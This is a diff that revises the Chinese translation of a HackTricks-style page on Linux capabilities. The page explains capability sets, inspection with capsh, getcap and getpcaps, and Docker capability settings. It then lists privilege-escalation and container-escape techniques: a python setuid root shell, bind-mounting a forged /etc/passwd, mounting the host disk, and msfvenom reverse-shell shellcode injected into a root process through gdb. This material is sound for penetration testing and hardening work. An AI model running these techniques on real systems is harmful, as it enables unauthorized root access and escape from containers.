@@ -1,69 +1,69 @@
-# Linux Capabilities
+# <span class="translation-source-anchor" id="linux-capabilities"></span>Linux 能力
 
 {{#include ../../banners/hacktricks-training.md}}
 
-Linux capabilities 将 **root 权限划分为更小且彼此独立的单元**，使进程可以仅拥有部分权限。这样可以避免不必要地授予完整的 root 权限，从而降低风险。<sup>[[3]](#references)[[4]](#references)[[5]](#references)[[14]](#references)</sup>
+Linux 能力将**root 权限拆分为更小且彼此独立的单元**，使进程能够仅拥有部分权限。这样可以避免不必要地授予完整的 root 权限，从而降低风险。<sup>[[3]](#references)[[4]](#references)[[5]](#references)[[14]](#references)</sup>
 
-### 问题：
+### <span class="translation-source-anchor" id="the-problem"></span>问题：
 
-- 普通用户执行某些操作时权限有限，例如打开 raw sockets 或绑定 1024 以下的 Internet 端口；capabilities 可以只授予所需操作的权限，而不是完整的 root 权限。<sup>[[14]](#references)</sup>
+- 普通用户的权限有限，例如无法执行打开原始套接字或绑定 1024 以下 Internet 端口等操作；能力机制可以只授予所需操作的权限，而不必授予完整的 root 权限。<sup>[[14]](#references)</sup>
 
-### Capability 集：
+### <span class="translation-source-anchor" id="capability-sets"></span>能力集合：
 
-Linux 会为每个线程提供以下 capability 集，并在进程更改凭据或执行文件时由内核应用相应限制。<sup>[[14]](#references)</sup>
+Linux 会为每个线程提供这些能力集合；当进程更改凭据或执行文件时，内核会应用相应的限制。<sup>[[14]](#references)</sup>
 
-1. **继承集 (CapInh)**：
+1. **可继承（CapInh）**：
 
-   - **用途**：当执行的文件具有匹配的可继承 file capabilities 时，标识哪些 capabilities 可以加入 `execve()` 后的 permitted 集。
-   - **功能**：线程的 inheritable 集会在 `execve()` 期间保留；它本身不会使这些 capabilities 生效。
-   - **限制**：向该集合添加 capability 受 permitted 集和 bounding 集的限制。<sup>[[14]](#references)</sup>
+   - **用途**：当执行的文件具有相匹配的文件可继承能力时，标识哪些能力可在 `execve()` 后加入许可集合。
+   - **功能**：线程的可继承集合会在 `execve()` 期间保留；仅有这些能力本身并不会使其生效。
+   - **限制**：向此集合添加能力受许可集合和边界集合的约束。<sup>[[14]](#references)</sup>
 
-2. **有效集 (CapEff)**：
+2. **有效（CapEff）**：
 
-   - **用途**：表示进程当前正在使用的实际 capabilities。
-   - **功能**：内核会检查此集合，以决定是否允许执行各种操作。对于文件，此集合可以是一个标志，用于指示是否将文件的 permitted capabilities 视为有效。
-   - **重要性**：有效集对于即时权限检查至关重要，它是进程可使用的活动 capability 集。
+   - **用途**：表示进程当前实际使用的能力。
+   - **功能**：内核会检查此能力集合，以决定是否授予执行各种操作的权限。对于文件，此集合可以是一个标志，用于指示是否将文件的许可能力视为有效。
+   - **重要性**：有效集合对于即时权限检查至关重要，它是进程可用的活动能力集合。
 
-3. **许可集 (CapPrm)**：
+3. **许可（CapPrm）**：
 
-   - **用途**：定义进程可以拥有的最大 capability 集。
-   - **功能**：进程可以将 capability 从 permitted 集提升到 effective 集，从而能够使用该 capability。进程也可以从 permitted 集中丢弃 capabilities。
-   - **边界**：如果 capability 被从该集合中丢弃，通常就无法恢复，除非执行授予该 capability 的文件或进行其他特权转换。<sup>[[14]](#references)</sup>
+   - **用途**：定义进程可拥有的最大能力集合。
+   - **功能**：进程可以将许可集合中的能力提升到有效集合，从而获得使用该能力的权限。进程也可以从许可集合中丢弃能力。
+   - **界限**：如果某项能力从此集合中被移除，通常无法恢复，除非执行授予该能力的文件，或发生其他特权转换。<sup>[[14]](#references)</sup>
 
-4. **边界集 (CapBnd)**：
+4. **边界（CapBnd）**：
 
-   - **用途**：限制进程在 `execve()` 期间可以从文件获取哪些 capabilities，以及可以向 inheritable 集添加哪些 capabilities。
-   - **功能**：该集合会在 `fork()` 后继承，并在 `execve()` 后保留；调用者拥有 `CAP_SETPCAP` 时，可以从中丢弃 capabilities。
-   - **使用场景**：从该集合中移除不必要的 capabilities，可以限制之后获取权限的可能性。<sup>[[14]](#references)</sup>
+   - **用途**：限制进程在 `execve()` 期间从文件获取的能力，以及可添加到可继承集合中的能力。
+   - **功能**：此集合会在 `fork()` 后继承，并在 `execve()` 后保留；调用者具有 `CAP_SETPCAP` 时，可以从中移除能力。
+   - **使用场景**：从此集合中移除不必要的能力，可以限制后续获取特权。<sup>[[14]](#references)</sup>
 
-5. **环境集 (CapAmb)**：
-   - **用途**：允许选定的 capabilities 在对非特权程序执行 `execve()` 后继续保持 permitted 和 effective 状态。
-   - **功能**：如果执行的文件没有特权，环境 capabilities 会添加到新的 permitted 集和 effective 集中。
-   - **限制**：只有同时存在于 permitted 集和 inheritable 集中的 capability 才能成为环境 capability；执行 set-user-ID/set-group-ID 文件或带有 capabilities 的文件会清除环境集。<sup>[[8]](#references)[[9]](#references)[[14]](#references)</sup>
+5. **环境（CapAmb）**：
+   - **用途**：允许选定的能力在对非特权程序执行 `execve()` 后继续保留在许可集合和有效集合中。
+   - **功能**：当执行的文件不具特权时，环境能力会添加到新的许可集和有效集。
+   - **限制**：能力只有同时存在于许可集和可继承集中时，才能成为环境能力；执行 set-user-ID/set-group-ID 文件或带有能力的文件时，环境能力集会被清空。<sup>[[8]](#references)[[9]](#references)[[14]](#references)</sup>
 
-## 进程与二进制文件的 Capabilities
+## <span class="translation-source-anchor" id="processes--binaries-capabilities"></span>进程与二进制文件的能力
 
-### 进程 Capabilities
+### <span class="translation-source-anchor" id="processes-capabilities"></span>进程能力
 
-要查看特定进程的 capabilities，请使用 /proc 目录中的 **status** 文件。由于其中提供了更多详细信息，我们只查看与 Linux capabilities 相关的内容。\
-请注意，所有运行中进程的 capability 信息都是按线程维护的，而 file capabilities 则存储在 `security.capability` 扩展属性中。<sup>[[14]](#references)[[15]](#references)</sup>
+若要查看特定进程的能力，请使用 /proc 目录中的 **status** 文件。由于其中提供了更多详细信息，我们只关注与 Linux 能力相关的信息。\
+请注意，对于所有正在运行的进程，能力信息都是按线程维护的；而文件能力则存储在 `security.capability` 扩展属性中。<sup>[[14]](#references)[[15]](#references)</sup>
 
-你可以在 /usr/include/linux/capability.h 中找到定义的 capabilities。
+你可以在 /usr/include/linux/capability.h 中找到已定义的能力。
 
-你可以通过 `cat /proc/self/status` 或 `capsh --print` 查看当前进程的 capabilities，也可以在 `/proc/<pid>/status` 中查看其他进程的 capabilities。<sup>[[15]](#references)[[26]](#references)</sup>
+你可以通过 `cat /proc/self/status` 或使用 `capsh --print` 查看当前进程的能力，也可以查看其他进程的能力`/proc/<pid>/status`。<sup>[[15]](#references)[[26]](#references)</sup>
 
 ```bash
 cat /proc/1234/status | grep Cap
 cat /proc/$$/status | grep Cap #This will print the capabilities of the current process
 ```
 
-此命令在大多数系统上应返回五行 capability。<sup>[[15]](#references)</sup>
+在大多数系统上，该命令应返回五行能力信息。<sup>[[15]](#references)</sup>
 
-- CapInh = 继承的 capabilities
-- CapPrm = 允许的 capabilities
-- CapEff = 有效的 capabilities
+- CapInh = 可继承能力
+- CapPrm = 许可能力
+- CapEff = 有效能力
 - CapBnd = 边界集
-- CapAmb = 环境 capabilities 集合
+- CapAmb = 环境能力集
 
 ```bash
 #These are the typical capabilities of a root owned process (all)
@@ -74,14 +74,14 @@ CapBnd: 0000003fffffffff
 CapAmb: 0000000000000000
 ```
 
-这些十六进制数字看不出含义。使用 `capsh` 工具，我们可以将它们解码为 capability 名称。<sup>[[26]](#references)</sup>
+这些十六进制数字难以理解。我们可以使用 `capsh` 工具将其解码为能力名称。<sup>[[26]](#references)</sup>
 
 ```bash
 capsh --decode=0000003fffffffff
 0x0000003fffffffff=cap_chown,cap_dac_override,cap_dac_read_search,cap_fowner,cap_fsetid,cap_kill,cap_setgid,cap_setuid,cap_setpcap,cap_linux_immutable,cap_net_bind_service,cap_net_broadcast,cap_net_admin,cap_net_raw,cap_ipc_lock,cap_ipc_owner,cap_sys_module,cap_sys_rawio,cap_sys_chroot,cap_sys_ptrace,cap_sys_pacct,cap_sys_admin,cap_sys_boot,cap_sys_nice,cap_sys_resource,cap_sys_time,cap_sys_tty_config,cap_mknod,cap_lease,cap_audit_write,cap_audit_control,cap_setfcap,cap_mac_override,cap_mac_admin,cap_syslog,cap_wake_alarm,cap_block_suspend,37
 ```
 
-现在来检查 `ping` 使用的 **capabilities**：
+现在来检查 `ping` 使用的**能力**：
 
 ```bash
 cat /proc/9491/status | grep Cap
@@ -95,13 +95,13 @@ capsh --decode=0000000000003000
 0x0000000000003000=cap_net_admin,cap_net_raw
 ```
 
-虽然这种方法可行，但还有一种更简单的方法。要查看正在运行的进程所拥有的 capabilities，请使用 **getpcaps** 工具并在后面加上进程 ID (PID)；它也接受进程 ID 列表。<sup>[[22]](#references)</sup>
+虽然这种方法可行，但还有一种更简单的方法。若要查看正在运行的进程的能力，请使用 **getpcaps** 工具，并在后面指定进程 ID（PID）；该工具也接受进程 ID 列表。<sup>[[22]](#references)</sup>
 
 ```bash
 getpcaps 1234
 ```
 
-让我们检查为 `tcpdump` 二进制文件赋予 `cap_net_admin` 和 `cap_net_raw` 后，它具备哪些 capabilities，以便嗅探网络（`tcpdump` 正在进程 9562 中运行）。<sup>[[22]](#references)[[25]](#references)</sup>
+在为 `tcpdump` 二进制文件授予 `cap_net_admin` 和 `cap_net_raw` 以便嗅探网络后，来检查它的能力（`tcpdump` 正在进程 9562 中运行）。<sup>[[22]](#references)[[25]](#references)</sup>
 
 ```bash
 #The following command give tcpdump the needed capabilities to sniff traffic
@@ -121,48 +121,48 @@ $ capsh --decode=0000000000003000
 0x0000000000003000=cap_net_admin,cap_net_raw
 ```
 
-如你所见，capabilities 与通过两种方式检查进程得到的结果相对应。`getpcaps` 工具使用 libcap 查询目标进程的 capabilities，并以文本形式输出；它接受一个或多个 PID。<sup>[[22]](#references)</sup>
+如你所见，能力信息与通过两种方式检查进程所得的结果一致。`getpcaps` 工具使用 libcap 查询目标进程的能力，并以文本形式输出；它接受一个或多个 PID。<sup>[[22]](#references)</sup>
 
-### 二进制文件 Capabilities
+### <span class="translation-source-anchor" id="binaries-capabilities"></span>二进制文件能力
 
-二进制文件可以拥有在执行期间生效的 file capabilities。例如，`ping` 二进制文件可能带有 `cap_net_raw` capability。<sup>[[14]](#references)</sup>
+二进制文件可以具有在执行期间应用的文件能力。例如，`ping` 二进制文件可能带有 `cap_net_raw` 能力。<sup>[[14]](#references)</sup>
 
 ```bash
 getcap /usr/bin/ping
 /usr/bin/ping = cap_net_raw+ep
 ```
 
-你可以使用 `getcap -r` **搜索带有 capabilities 的二进制文件**。<sup>[[23]](#references)</sup>
+你可以使用 `getcap -r` **搜索具有能力的二进制文件**。<sup>[[23]](#references)</sup>
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-### 使用 capsh 丢弃 capabilities
+### <span class="translation-source-anchor" id="dropping-capabilities-with-capsh"></span>使用 capsh 丢弃能力
 
-如果我们从当前 bounding set 中移除 `CAP_NET_RAW`，需要该 capability 的程序就不应再能够使用它。<sup>[[26]](#references)</sup>
+如果我们从当前的边界集合中移除 `CAP_NET_RAW`，需要此能力的程序就不能再使用它了。<sup>[[26]](#references)</sup>
 
 ```bash
 capsh --drop=cap_net_raw --print -- -c "tcpdump"
 ```
 
-除了 _capsh_ 本身的输出外，_tcpdump_ 命令本身也应该报错。
+除了 _capsh_ 本身的输出之外，_tcpdump_ 命令本身也应该会报错。
 
-> /bin/bash: /usr/sbin/tcpdump: Operation not permitted
+> /bin/bash: /usr/sbin/tcpdump: 操作不允许
 
-该错误表明，从 bounding set 中移除 `CAP_NET_RAW` 后，`tcpdump` 无法使用请求的 file capability 执行。
+此错误表明，从边界集合中移除 `CAP_NET_RAW` 后，`tcpdump` 无法凭借所请求的文件能力执行。
 
-### 移除 Capabilities
+### <span class="translation-source-anchor" id="remove-capabilities"></span>移除能力
 
-你可以使用 `setcap -r` 移除文件的 capabilities。<sup>[[25]](#references)</sup>
+你可以使用 `setcap -r` 移除文件的能力。<sup>[[25]](#references)</sup>
 
 ```bash
 setcap -r </path/to/binary>
 ```
 
-## 用户能力
+## <span class="translation-source-anchor" id="user-capabilities"></span>用户能力
 
-Linux 不会直接为登录用户分配文件 capabilities，但 `pam_cap` PAM 模块可以使用 `/etc/security/capability.conf` 为已通过身份验证的会话设置可继承的 capabilities。<sup>[[16]](#references)</sup> 每个条目都会将以逗号分隔的 capability 名称或编号映射到一个或多个用户名。<sup>[[17]](#references)</sup>
+Linux 不会将文件能力直接分配给登录用户， 但 `pam_cap` PAM 模块可以使用 `/etc/security/capability.conf` 为经过身份验证的会话设置可继承能力。<sup>[[16]](#references)</sup>每条配置都会将以逗号分隔的能力名称或编号映射到 一个或多个用户名。<sup>[[17]](#references)</sup>
 文件示例：
 
 ```bash
@@ -179,9 +179,9 @@ cap_net_admin,cap_net_raw    jrnetadmin
 cap_sys_admin,22,25          jrsysadmin
 ```
 
-## 环境能力
+## <span class="translation-source-anchor" id="environment-capabilities"></span>环境能力
 
-编译以下程序后，即可在提供 capabilities 的环境中**启动 bash shell**。<sup>[[14]](#references)</sup>
+编译以下程序后，即可**在提供能力的环境中启动一个 bash shell**。<sup>[[14]](#references)</sup>
 
 ```c:ambient.c
 /*
@@ -279,7 +279,7 @@ sudo setcap cap_setpcap,cap_net_raw,cap_net_admin,cap_sys_nice+eip ambient
 ./ambient /bin/bash
 ```
 
-在**由已编译的 ambient 二进制文件执行的 bash 中**，可以观察到**新的 capabilities**（普通用户在“current”部分不会拥有任何 capability）。<sup>[[14]](#references)</sup>
+在**由已编译的环境二进制文件执行的 bash shell**中，可以看到**新增的能力**（普通用户在“当前”部分不会拥有任何能力）。<sup>[[14]](#references)</sup>
 
 ```bash
 capsh --print
@@ -287,15 +287,15 @@ Current: = cap_net_admin,cap_net_raw,cap_sys_nice+eip
 ```
 
 > [!CAUTION]
-> 你**只能添加同时存在于 permitted 集和 inheritable 集中的 capabilities**。<sup>[[14]](#references)</sup>
+> 你**只能添加同时存在于**许可集和可继承集中的能力。<sup>[[14]](#references)</sup>
 
-### Capability-aware/Capability-dumb 二进制文件
+### <span class="translation-source-anchor" id="capability-awarecapability-dumb-binaries"></span>能力感知型／能力无感知型二进制文件
 
-Capability-dumb 二进制文件是指具有文件 capabilities、但不使用 libcap 管理这些 capabilities 的程序。如果其文件 effective 位已设置，内核会将文件的 permitted capabilities 启用到进程的 effective 集中；如果进程未获得所有 permitted capabilities，执行可能会失败。<sup>[[14]](#references)</sup>
+能力无感知型二进制文件是指设置了文件能力、但不使用 libcap 管理这些能力的程序。如果设置了文件有效位，内核就会将文件的许可能力启用到进程的有效集合中；如果进程未获得所有许可能力，执行就可能失败。<sup>[[14]](#references)</sup>
 
-## 服务 Capabilities
+## <span class="translation-source-anchor" id="service-capabilities"></span>服务能力
 
-以 root 身份运行的系统服务，除非执行环境对其进行限制，否则可能保留广泛的 capabilities。在 systemd 单元中，`User=` 用于指定服务用户，而 `AmbientCapabilities=` 会将指定的 capabilities 添加到所执行进程的 ambient 集中。<sup>[[18]](#references)</sup>
+以 root 身份运行的系统服务可能会保留广泛的能力，除非其执行环境对这些能力加以限制。在 systemd 单元中，`User=`用于选择服务用户，而 `AmbientCapabilities=`则会将指定能力添加到被执行进程的环境能力集合中。<sup>[[18]](#references)</sup>
 
 ```bash
 [Service]
@@ -303,9 +303,9 @@ User=bob
 AmbientCapabilities=CAP_NET_BIND_SERVICE
 ```
 
-## Docker 容器中的能力
+## <span class="translation-source-anchor" id="capabilities-in-docker-containers"></span>Docker 容器中的能力
 
-Docker 启动容器时会使用默认能力集，可通过 `--cap-add` 和 `--cap-drop` 修改；可以使用 `amicontained` 检查示例容器。<sup>[[19]](#references)[[24]](#references)</sup>
+Docker 启动容器时会赋予一组默认能力，可以通过 `--cap-add` 和 `--cap-drop` 修改；可以使用 `amicontained` 检查容器示例。<sup>[[19]](#references)[[24]](#references)</sup>
 
 ```bash
 docker run --rm -it  r.j3ss.co/amicontained bash
@@ -322,11 +322,11 @@ docker run --rm -it --cap-add=ALL r.j3ss.co/amicontained bash
 docker run --rm -it  --cap-drop=ALL --cap-add=SYS_PTRACE r.j3ss.co/amicontained bash
 ```
 
-## 提权/容器逃逸
+## <span class="translation-source-anchor" id="privesccontainer-escape"></span>权限提升／容器逃逸
 
-Capabilities 在你**执行特权操作后想要限制自己的进程**时很有用（例如设置 chroot 并绑定到套接字后）。不过，也可以通过传入恶意命令或参数来利用它们，而这些命令或参数会以 root 身份运行。<sup>[[2]](#references)</sup>
+执行特权操作后，**如果你想限制自己的进程**（例如设置 chroot 并绑定套接字后），能力会很有用。不过，也可以通过向进程传递恶意命令或参数来利用这些能力，而这些命令或参数随后会以 root 身份运行。<sup>[[2]](#references)</sup>
 
-你可以使用 `setcap` 为程序设置 file capabilities，并使用 `getcap` 查询它们。<sup>[[23]](#references)[[25]](#references)</sup>
+你可以使用 `setcap` 强制为程序设置文件能力，并使用 `getcap` 查询这些能力。<sup>[[23]](#references)[[25]](#references)</sup>
 
 ```bash
 #Set Capability
@@ -337,17 +337,17 @@ getcap /sbin/ping
 /sbin/ping = cap_net_raw+ep
 ```
 
-对于 file-capability 文本，`+ep` 会将指定的 capability 提升到 effective 和 permitted 集合中；`-` 会降低选定的标志。<sup>[[21]](#references)</sup>
+对于文件能力文本，`+ep`会将指定能力添加到有效集和许可集；`-`则会降低所选标志。<sup>[[21]](#references)</sup>
 
-要查找系统或文件夹中具有 capabilities 的程序，请使用 `getcap -r`。<sup>[[23]](#references)</sup>
+要查找系统或文件夹中具有能力的程序，请使用 `getcap -r`。<sup>[[23]](#references)</sup>
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-### 利用示例
+### <span class="translation-source-anchor" id="exploitation-example"></span>利用示例
 
-在以下示例中，发现二进制文件 `/usr/bin/python2.6` 存在 privesc 漏洞：
+在以下示例中，发现二进制文件 `/usr/bin/python2.6` 存在提权漏洞：
 
 ```bash
 setcap cap_setuid+ep /usr/bin/python2.7
@@ -357,7 +357,7 @@ setcap cap_setuid+ep /usr/bin/python2.7
 /usr/bin/python2.7 -c 'import os; os.setuid(0); os.system("/bin/bash");'
 ```
 
-**Capabilities** 是 `tcpdump` 允许任何用户嗅探数据包所需的权限：
+允许 **任何用户嗅探数据包**所需的 `tcpdump`**能力**：
 
 ```bash
 setcap cap_net_raw,cap_net_admin=eip /usr/sbin/tcpdump
@@ -365,24 +365,24 @@ getcap /usr/sbin/tcpdump
 /usr/sbin/tcpdump = cap_net_admin,cap_net_raw+eip
 ```
 
-### 省略 capability 名称的特殊情况
+### <span class="translation-source-anchor" id="the-special-case-of-an-omitted-capability-name"></span>省略能力名称的特殊情况
 
-在 libcap 的文本格式中，`getcap myelf` 报告 `myelf =ep` 表示**所有 capabilities**都标记为 effective 和 permitted，但仍受正在执行的进程的 bounding set、user namespace 及其他执行限制约束。空的 file capability set 写作 `myelf =`（没有 `e` 或 `p`）；它与没有 capability 属性的文件不同。`=ep` 文件本身不会将进程 UID 更改为 root，但能够使用 `CAP_DAC_READ_SEARCH` 或 `CAP_DAC_OVERRIDE` 的程序可以读取其 Unix UID 原本无权读取的文件。在将程序的输入选项视为特权文件读取路径之前，请确认实际可执行文件的文件模式、namespace 和 effective capabilities。参见 libcap 的 [capability text format](https://man7.org/linux/man-pages/man7/cap_text_formats.7.html) 和 [empty-value behavior](https://man7.org/linux/man-pages/man8/getcap.8.html)。<sup>[[14]](#references)</sup>
+在 libcap 的文本格式中，`getcap myelf` 报告 `myelf =ep`，表示**所有能力**都被标记为有效且许可，但仍受执行进程的能力边界集、用户命名空间及其他执行限制约束。空文件能力集表示为 `myelf =`（没有 `e` 或 `p`）；它不同于不带能力属性的文件。`=ep` 文件本身不会将进程 UID 更改为 root，但能够使用 `CAP_DAC_READ_SEARCH` 或 `CAP_DAC_OVERRIDE` 的程序可能读取其 Unix UID 原本无权读取的文件。在将其输入选项视为特权文件读取途径之前，请确认实际可执行文件的文件模式、命名空间和有效能力。参见 libcap 的[能力文本格式](https://man7.org/linux/man-pages/man7/cap_text_formats.7.html)和[空值行为](https://man7.org/linux/man-pages/man8/getcap.8.html)。<sup>[[14]](#references)</sup>
 
 ## CAP_SYS_ADMIN
 
-**[`CAP_SYS_ADMIN`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** 是一种权限极强的 Linux capability，因其广泛的**管理权限**（例如挂载设备或操作内核功能）而常被视为接近 root 级别的权限。虽然它对于模拟完整系统的容器不可或缺，但由于可能导致权限提升和系统受损，**`CAP_SYS_ADMIN` 会带来重大的安全挑战**，尤其是在容器化环境中。因此，使用它时应进行严格的安全评估并谨慎管理；对于特定应用的容器，应优先移除此 capability，以遵循**最小权限原则**并缩小攻击面。<sup>[[14]](#references)</sup>
+**[`CAP_SYS_ADMIN`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** 是一种效力极强的 Linux 能力，因其广泛的**管理权限**（例如挂载设备或操纵内核功能），通常被视为接近 root 级别的能力。虽然对于模拟整个系统的容器而言不可或缺，但 **`CAP_SYS_ADMIN` 会带来重大的安全挑战**，尤其是在容器化环境中，因为它可能导致权限提升和系统遭到破坏。因此，使用它时应进行严格的安全评估并谨慎管理， 并强烈建议在特定应用的容器中移除此能力，以遵循**最小权限原则**并缩小攻击面。<sup>[[14]](#references)</sup>
 
-对于 namespace 切换，权限范围很重要：`setns()` 会针对拥有目标 namespace 的 user namespace 检查 `CAP_SYS_ADMIN`。进入 mount namespace 还要求调用者的 user namespace 中具有 `CAP_SYS_CHROOT`。因此，仅在私有 remapped user namespace 内持有的 capability，并不能授予进入任意初始 host namespace 的权限。<sup>[[14]](#references)</sup>
+对于命名空间切换，作用范围至关重要：`setns()` 会针对拥有目标命名空间的用户命名空间检查 `CAP_SYS_ADMIN`。进入挂载命名空间还要求调用者的用户命名空间中具有 `CAP_SYS_CHROOT`。因此，仅在私有重映射用户命名空间中持有的能力，并不能授予任意进入初始主机命名空间的权限。<sup>[[14]](#references)</sup>
 
-**使用二进制文件的示例**
+**二进制文件示例**
 
 ```bash
 getcap -r / 2>/dev/null
 /usr/bin/python2.7 = cap_sys_admin+ep
 ```
 
-使用 python，你可以将修改过的 _passwd_ 文件挂载到真实的 _passwd_ 文件之上：
+使用 Python，你可以将修改后的 _passwd_ 文件挂载到真实的 _passwd_ 文件之上：
 
 ```bash
 cp /etc/passwd ./ #Create a copy of the passwd file
@@ -390,7 +390,7 @@ openssl passwd -1 -salt abc password #Get hash of "password"
 vim ./passwd #Change roots passwords of the fake passwd file
 ```
 
-最后，将修改后的 `passwd` 文件 **mount** 到 `/etc/passwd`：
+最后，将修改后的 `passwd` 文件**挂载**到 `/etc/passwd` 上：
 
 ```python
 from ctypes import *
@@ -405,11 +405,11 @@ mountflags = MS_BIND
 libc.mount(source, target, filesystemtype, mountflags, options)
 ```
 
-然后你就可以使用密码 "password" 以 root 身份执行 **`su`**。
+这样，你就可以使用密码“password”以 root 身份执行 **`su`**。
 
-**带环境变量的示例（Docker breakout）**
+**环境示例（Docker 容器逃逸）**
 
-你可以使用以下命令检查 docker 容器中启用的 capabilities：
+你可以使用以下命令检查 Docker 容器中已启用的能力：
 
 ```
 capsh --print
@@ -424,11 +424,11 @@ gid=0(root)
 groups=0(root)
 ```
 
-在前面的输出中可以看到，SYS_ADMIN capability 已启用。<sup>[[14]](#references)</sup>
+在前面的输出中可以看到，SYS_ADMIN 能力已启用。<sup>[[14]](#references)</sup>
 
-- **Mount**
+- **挂载**
 
-如果具备适当的设备和 namespace 访问权限，这可以让 Docker 容器**挂载主机磁盘并访问其内容**。设备节点必须对应真实的主机设备，设备 cgroup 必须允许访问该设备，而且要挂载基于块设备的文件系统，必须在初始用户 namespace 中拥有 `CAP_SYS_ADMIN`。<sup>[[14]](#references)</sup>
+具备适当的设备和命名空间访问权限后，这可以让 Docker 容器**挂载主机磁盘并访问其内容**。设备节点必须对应真实的主机设备，设备 cgroup 必须允许访问该设备，并且挂载基于块设备的文件系统需要在初始用户命名空间中具备 `CAP_SYS_ADMIN`。<sup>[[14]](#references)</sup>
 
 ```bash
 lsblk -o NAME,PATH,TYPE,SIZE,FSTYPE,MOUNTPOINTS
@@ -442,7 +442,7 @@ umount /mnt/host
 - **完全访问**
 
 在前一种方法中，我们成功访问了主机磁盘。\
-如果主机正在运行 **ssh** 服务器，你可以**在挂载的磁盘中创建一个用户**，然后通过 SSH 访问它。<sup>[[14]](#references)</sup>
+如果主机运行着 **ssh** 服务器，你可以**在已挂载的磁盘中创建一个用户**，并通过 SSH 访问它。<sup>[[14]](#references)</sup>
 
 ```bash
 #Like in the example before, the first step is to mount the docker host disk
@@ -458,15 +458,15 @@ chroot /mnt/host adduser john
 ssh john@172.17.0.1 -p 2222
 ```
 
-在 `/mnt/host` 下直接读取和写入，已经可以访问主机文件系统。最后的 `chroot` 只是为了方便使用路径，而且还需要 `CAP_SYS_CHROOT`；它并不是实现逃逸的步骤。
+直接读写 `/mnt/host` 下的内容，本身就意味着可以访问主机文件系统。最后的 `chroot` 只是为了方便使用路径，此外还需要 `CAP_SYS_CHROOT`；它并不是造成逃逸的步骤。
 
 ## CAP_SYS_PTRACE
 
-使用 `CAP_SYS_PTRACE`，进程可以跟踪和检查其 PID namespace 中可见的其他进程。要从 Docker 容器中 targeting 主机进程，可通过 `--pid=host` 共享主机 PID namespace（或加入包含目标进程的 namespace）。<sup>[[14]](#references)[[20]](#references)</sup>
+具备 `CAP_SYS_PTRACE` 后，进程可以跟踪和检查其 PID 命名空间中可见的其他进程。若要从 Docker 容器中针对主机进程操作，请与主机共享 PID 命名空间，即使用 `--pid=host`（或加入包含目标进程的命名空间）。<sup>[[14]](#references)[[20]](#references)</sup>
 
-**[`CAP_SYS_PTRACE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** 授予使用 `ptrace(2)` 提供的调试和系统调用跟踪功能，以及 `process_vm_readv(2)` 和 `process_vm_writev(2)` 等跨内存附加调用的能力。虽然它对于诊断和监控非常有用，但如果启用了 `CAP_SYS_PTRACE`，却没有采取限制措施（例如针对 `ptrace(2)` 设置 seccomp filter），就可能严重削弱系统安全性。具体来说，它可被利用来绕过其他安全限制，尤其是 seccomp 施加的限制，[例如这个概念验证（PoC）](https://gist.github.com/thejh/8346f47e359adecd1d53)所展示的情况。<sup>[[10]](#references)</sup>
+**[`CAP_SYS_PTRACE`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** 允许使用 `ptrace(2)` 提供的调试和系统调用跟踪功能，以及 `process_vm_readv(2)` 和 `process_vm_writev(2)` 等跨进程内存访问调用。虽然 `CAP_SYS_PTRACE` 对诊断和监控很有用，但如果启用后没有采取限制措施（例如对 `ptrace(2)` 使用 seccomp 过滤器），就可能严重削弱系统安全性。具体来说，它可能被利用来绕过其他安全限制，尤其是 seccomp 施加的限制，[例如这个概念验证（PoC）](https://gist.github.com/thejh/8346f47e359adecd1d53)就展示了这一点。<sup>[[10]](#references)</sup>
 
-**使用二进制文件的示例（python）**
+**二进制示例（python）**
 
 ```bash
 getcap -r / 2>/dev/null
@@ -560,17 +560,17 @@ print("Final Instruction Pointer: " + hex(registers.rip))
 libc.ptrace(PTRACE_DETACH, pid, None, None)
 ```
 
-**使用二进制文件的示例（gdb）**
+**二进制示例（gdb）**
 
-具有 `ptrace` capability 的 `gdb`：
+具备 `ptrace` 能力的 `gdb`：
 
 ```
 /usr/bin/gdb = cap_sys_ptrace+ep
 ```
 
-调试器上的 capability 只能作为审查线索。检查当前进程是否能执行该确切文件（包括组权限和 ACL 权限）、执行后 `CAP_SYS_PTRACE` 是否处于 effective 状态，以及在同一 PID namespace 中是否能看到并附加到权限更高的目标。`no_new_privs`、`nosuid` 挂载、capability bounding set、Yama、seccomp 或 LSM 都可能改变结果。请参阅 [`capabilities(7)`](https://man7.org/linux/man-pages/man7/capabilities.7.html) 和 [kernel 的 Yama 文档](https://docs.kernel.org/admin-guide/LSM/Yama.html)。枚举文件和进程元数据，不要附加到目标。
+调试器上的能力只能作为审查线索。请检查当前进程是否能执行该确切文件（包括组权限和 ACL 权限），以及执行后 `CAP_SYS_PTRACE` 是否有效， 并检查同一 PID 命名空间中是否有可见且可附加的高权限目标进程。`no_new_privs`、`nosuid` 挂载、能力边界集、Yama、seccomp 或 LSM 都可能改变结果。请参阅 [`capabilities(7)`](https://man7.org/linux/man-pages/man7/capabilities.7.html) 和[内核的 Yama 文档](https://docs.kernel.org/admin-guide/LSM/Yama.html)。枚举文件和进程元数据，但不附加到目标进程。
 
-使用 msfvenom 创建 shellcode，通过 gdb 注入内存。
+使用 msfvenom 创建 shellcode，以便通过 gdb 注入内存
 
 ```python
 # msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.11 LPORT=9001 -f py -o revshell.py
@@ -596,7 +596,7 @@ for i in range(0, len(buf), 8):
 	print(f"set {{long}}($rip+{i}) = {chunks}")
 ```
 
-使用 gdb 调试 root 进程，并复制粘贴之前生成的 gdb 命令行：
+使用 gdb 调试 root 进程，并复制粘贴先前生成的 gdb 命令行：
 
 ```bash
 # Let's write the commands to a file
@@ -621,9 +621,9 @@ process 207009 is executing new program: /usr/bin/dash
 [...]
 ```
 
-**带环境示例（Docker breakout）- 另一种 gdb 滥用**
+**环境示例（Docker 逃逸）——另一种 gdb 滥用方式**
 
-如果已安装 **GDB**（或者可以安装，例如运行 `apk add gdb` 或 `apt install gdb`），你可以**调试一个可见的主机进程**，并让它调用 `system` 函数。这需要在目标的 user namespace 中拥有有效的 `CAP_SYS_PTRACE`，并且能够看到主机 PID；**不需要** `CAP_SYS_ADMIN`。Yama、不可转储状态、seccomp 和 LSM 策略仍可能阻止附加进程。
